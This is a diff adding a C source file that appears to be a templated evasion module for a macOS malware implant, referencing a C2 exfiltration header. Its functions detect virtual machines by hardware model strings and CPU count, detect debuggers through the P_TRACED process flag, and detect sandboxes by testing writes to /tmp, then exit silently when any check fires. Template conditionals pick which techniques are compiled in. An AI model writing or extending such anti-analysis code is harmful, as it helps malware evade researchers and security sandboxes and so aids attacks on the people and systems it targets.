@@ -1,0 +1,72 @@
+#include "mod_evasion.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <time.h>
+#include <sys/sysctl.h>
+#include <sys/types.h>
+#include <mach/mach.h>
+
+int mod_evasion_init(void)    { return 0; }
+void mod_evasion_cleanup(void) {}
+
+/* ── VM/Sandbox detection ────────────────────────────────────────────── */
+static int _is_vm(void) {
+    /* Check hw.model sysctl — VMware/Parallels/VirtualBox set recognisable strings */
+    char model[128] = {0};
+    size_t len = sizeof(model);
+    sysctlbyname("hw.model", model, &len, NULL, 0);
+    if (strstr(model, "VMware")   ||
+        strstr(model, "Parallels")||
+        strstr(model, "VirtualBox")) return 1;
+
+    /* Check CPU count — real Macs have ≥ 4; most VMs use fewer */
+    int ncpu = 0; len = sizeof(ncpu);
+    sysctlbyname("hw.physicalcpu", &ncpu, &len, NULL, 0);
+    if (ncpu < 2) return 1;
+
+    return 0;
+}
+
+static int _is_debugged(void) {
+    /* P_TRACED flag in kinfo_proc */
+    struct kinfo_proc info;
+    size_t len = sizeof(info);
+    int mib[4] = { CTL_KERN, KERN_PROC, KERN_PROC_PID, getpid() };
+    sysctl(mib, 4, &info, &len, NULL, 0);
+    return (info.kp_proc.p_flag & P_TRACED) != 0;
+}
+
+static int _check_sandbox(void) {
+    /* If we can't write to /tmp, we're likely sandboxed */
+    char tmp[] = "/tmp/.ev_XXXXXX";
+    int fd = mkstemp(tmp);
+    if (fd < 0) return 1;
+    close(fd); unlink(tmp);
+    return 0;
+}
+
+int mod_evasion_tick(const char *host, int port) {
+    (void)host; (void)port;
+{% if mod.techniques is not defined or "vm_detect" in (mod.techniques | default([])) %}
+    if (_is_vm()) { _exit(0); }
+{% endif %}
+{% if mod.techniques is not defined or "debug_detect" in (mod.techniques | default([])) %}
+    if (_is_debugged()) { _exit(0); }
+{% endif %}
+{% if mod.techniques is not defined or "sandbox_detect" in (mod.techniques | default([])) %}
+    if (_check_sandbox()) { _exit(0); }
+{% endif %}
+    return 0;
+}
+
+int mod_evasion_trigger(const char *host, int port) {
+    return mod_evasion_tick(host, port);
+}
+
+void mod_evasion_sleep(unsigned int ms) {
+    usleep((useconds_t)ms * 1000u);
+}
